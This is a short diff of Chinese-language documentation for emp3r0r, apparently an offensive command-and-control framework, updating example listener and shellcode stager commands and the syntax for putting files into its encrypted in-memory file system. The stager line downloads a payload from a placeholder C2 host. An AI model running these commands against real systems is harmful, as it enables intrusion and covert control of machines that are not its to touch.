@@ -56,7 +56,7 @@
 
 ```bash
 listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
-shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080 --LISTENER_TYPE http
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 模块名和模块标志会通过 Cobra/Carapace 进行补全。带固定可选值的标志也应补全其允许值。
@@ -183,6 +183,6 @@ JSON 模式与 COFF 模块保持一致：
 
 emp3r0r 为 agent 操作实现了一个透明的、由内存支持的文件系统。
 
-- **前缀**：使用 `mem://` 前缀来指定内存存储 (例如 `put local_file mem://remote_name`)。
+- **前缀**：使用 `mem://` 前缀来指定内存存储 (例如 `put --src local_file --dst mem:///remote_name`)。
 - **加密**：文件在内存中透明加密。
 - **自动溢出**：如果内存消耗超过限制，文件会自动溢出到加密的磁盘存储中。
